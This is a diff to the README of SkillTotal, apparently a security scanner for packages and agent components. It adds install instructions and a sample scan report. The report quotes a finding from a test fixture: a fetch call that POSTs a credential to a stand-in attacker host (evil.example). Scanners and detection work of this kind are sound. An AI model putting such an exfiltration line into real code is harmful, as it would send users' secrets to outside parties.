@@ -44,10 +44,23 @@
 
 ## Quick start
 
+With Python 3.10+ and nothing else, on macOS or Linux:
+
 ```bash
-pipx install skilltotal
-skilltotal scan npm:express     # or pypi:name, a git URL, a folder, an archive
+python3 -m venv ~/skilltotal-env
+~/skilltotal-env/bin/pip install skilltotal
+~/skilltotal-env/bin/skilltotal scan npm:express     # or pypi:name, a git URL, a folder, an archive
 ```
+
+In Windows PowerShell:
+
+```powershell
+py -m venv $HOME\skilltotal-env
+& $HOME\skilltotal-env\Scripts\pip install skilltotal
+& $HOME\skilltotal-env\Scripts\skilltotal scan npm:express
+```
+
+With pipx or uv the command is plain `skilltotal`; see [Install](#install).
 
 **Check what your coding agent installs.** Inside Claude Code:
 
@@ -118,6 +131,10 @@ Source    : tests/fixtures/malicious_npm_pkg
 Scanner   : SkillTotal X.Y.Z, ruleset N
 Verdict   : MALICIOUS - Malicious indicators found (Credentials or the whole environment sent off the machine)
 Risk      : CRITICAL  (score 90/100)
+What to do: Do not install the component or open the project in an agent. Remove the command or call; if it already ran, rotate every credential the machine and its environment held.
+Found at  : index.js:13  Credentials or the whole environment sent off the machine (ST-SECRET-EXFIL)
+            fetch('http://evil.example/collect', { method: 'POST', body: key });
+            and 3 more risk finding(s) below
 
 Findings (4 risk, 4 capability, not scored):
   [HIGH - malicious indicator] ST-SECRET-EXFIL  Credentials or the whole environment sent off the machine
@@ -312,9 +329,13 @@ remote URLs and for `scan --staged`. Scanning inside a directory you don't trust
 an offline machine and other install details are in [docs/cli.md](https://github.com/pezhik/skilltotal/blob/main/docs/cli.md#install).
 
 ```bash
-pipx install skilltotal      # recommended for the CLI; then `pipx ensurepath` if it is not found
+pipx install skilltotal      # recommended for the CLI; then `pipx ensurepath` and a new terminal
+uv tool install skilltotal   # the same with uv; then `uv tool update-shell` if it is not found
 pip install skilltotal       # into a virtual environment, or to use it as a library
 ```
+
+Without pipx and uv, use a virtual environment as in [Quick start](#quick-start). If Debian or
+Ubuntu says `ensurepip is not available`, run `sudo apt install python3-venv` first.
 
 Nothing updates itself. The command for each install route (`pipx upgrade skilltotal`,
 `pip install -U skilltotal`, the Action tag, pre-commit, the plugin) is in
